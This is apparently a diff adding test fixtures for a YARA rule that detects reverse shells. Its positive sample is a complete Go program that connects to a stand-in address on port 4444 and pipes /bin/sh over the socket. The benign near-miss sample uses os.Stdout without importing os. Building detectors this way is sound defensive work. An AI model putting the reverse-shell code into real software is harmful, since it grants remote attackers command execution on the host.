@@ -1,0 +1,44 @@
+# Fixtures for YARA rule `threat-network-reverse-shell` (threat-network-reverse-shell.yar).
+# Materialized into an isolated temp directory and scanned through the
+# real Analyzer, so path filters, ecosystem externals and findings
+# recording are all exercised. `path:` sets the on-disk location for
+# manifest-scoped rules; it defaults to `file:`. `ecosystem:` overrides
+# the ecosystem inferred from the file extension.
+
+# Must produce at least one finding for the rule.
+positive:
+  - file: threat-network-reverse-shell.go
+    content: |
+      package main
+
+      import (
+      	"net"
+      	"os/exec"
+      )
+
+      // Socket-to-command stdio wiring.
+      func main() {
+      	conn, _ := net.Dial("tcp", "198.51.100.2:4444")
+      	cmd := exec.Command("/bin/sh")
+      	cmd.Stdin = conn
+      	cmd.Stdout = conn
+      	cmd.Stderr = conn
+      	_ = cmd.Run()
+      }
+
+# Must produce no finding for the rule.
+benign:
+  - file: threat-network-reverse-shell.go
+    content: |
+      package main
+
+      import "os/exec"
+
+      // Go benign near-miss: running a fixed command with output wired to the
+      // process's own stdio — no network socket in the chain.
+      func main() {
+      	cmd := exec.Command("date")
+      	cmd.Stdout = os.Stdout
+      	cmd.Stderr = os.Stderr
+      	_ = cmd.Run()
+      }
